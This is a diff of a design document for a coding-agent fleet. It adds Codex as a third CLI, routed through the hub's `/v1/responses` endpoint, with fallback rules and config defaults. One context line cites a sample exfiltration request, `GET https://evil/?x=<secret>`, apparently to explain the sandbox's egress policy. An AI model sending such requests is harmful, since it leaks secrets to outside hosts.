@@ -414,7 +414,7 @@ axis, because `GET https://evil/?x=<secret>` is exfiltration with a GET.
 ### The fleet's ordered CLI list
 
 Which coding CLIs the fleet runs is hub configuration: `MAC_CODING_AGENTS` on the
-hub, an ordered comma list (known CLIs: `opencode`, `claude`; default
+hub, an ordered comma list (known CLIs: `opencode`, `claude`, `codex`; default
 `opencode`). Workers inherit it. The hub projects its list, and its
 `MAC_CLAUDE_MODEL` and `MAC_JUDGE_MODEL` when set, into every assignment as
 `metadata.runtime.coding_policy` (a task cannot carry its own), and returns the
@@ -436,7 +436,8 @@ host, and moves to the next only on a structured route failure:
 | `route_upstream_unavailable` | the same, with a 5xx or an unreachable upstream (502) | the task's `llm.route` records |
 
 The route records are the hub router's own per-request `llm.route` entries
-(`/v1/chat/completions` for opencode, `/v1/messages` for Claude Code); no
+(`/v1/chat/completions` for opencode, `/v1/messages` for Claude Code,
+`/v1/responses` for Codex); no
 transcript is read. A failing test, a judge's `not_met` or a bad diff is the
 task's outcome and never moves the list. Each CLI runs at most once per attempt,
 and the next one continues in the same workspace. The task board shows each skip
@@ -450,7 +451,13 @@ in `MAC_ROUTER_PROVIDERS`.
 
 opencode gets its model from the hub's OpenAI-compatible router
 (`$MAC_HUB_URL/v1`). Claude Code uses the router's Anthropic-shaped
-`/v1/messages` with the same per-task token.
+`/v1/messages` with the same per-task token, and Codex uses its OpenAI
+Responses front door, `/v1/responses` (current Codex rejects chat completions).
+The hub serves `/v1/responses` only when it has a provider on `api.openai.com`
+(or one named by `MAC_ROUTER_RESPONSES_PROVIDER`); without one it answers 404 and
+the preflight moves the executor on to the next CLI. Codex's home is
+`.mac-agent/codex` in the workspace, with a generated `config.toml` whose only
+provider is `machub` and which holds no secret.
 
 The worker token never enters the sandbox: it can claim tasks and write the
 ledger. Instead, for each task:
@@ -616,7 +623,7 @@ route produces one Slack notification rather than one notification per task.
 | Variable | Default | Meaning |
 | --- | --- | --- |
 | `MAC_PREFER_CODING_AGENT` | `1` | master switch; `0` disables the coding route and the executor fails closed |
-| `MAC_CODING_AGENTS` | `opencode` | hub setting: the fleet's ordered coding-CLI list (`opencode`, `claude`), inherited by workers |
+| `MAC_CODING_AGENTS` | `opencode` | hub setting: the fleet's ordered coding-CLI list (`opencode`, `claude`, `codex`), inherited by workers |
 | `MAC_CLAUDE_MODEL` | `claude-opus-4-8` | hub setting, inherited: the model Claude Code runs on |
 | `MAC_JUDGE_MODEL` | `claude-opus-4-8` | hub setting, inherited: the independent judge's model |
 | `MAC_CODING_AGENT` | _(unset)_ | deprecated; `off` still disables the coding route |
